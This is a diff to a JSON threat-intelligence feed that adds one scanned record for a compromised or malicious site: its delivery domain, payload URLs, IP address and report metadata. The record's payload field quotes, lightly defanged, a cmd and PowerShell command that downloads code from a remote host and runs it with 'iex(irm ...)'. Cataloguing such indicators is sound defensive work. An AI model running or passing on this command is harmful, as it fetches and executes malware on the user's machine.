@@ -1463,5 +1463,31 @@
     ],
     "ReportId": "cmxeh2d9105kj0omlosdul43k",
     "ScannedAt": "2026-12-08T09:03:37.368000+00:00"
+  },
+  {
+    "UrlDomain": "mncconsulting.co.ke",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "57.128.52.136"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxelnih405ts0omlh53xfnp8",
+    "ScannedAt": "2026-12-08T11:12:02.428000+00:00"
   }
 ]
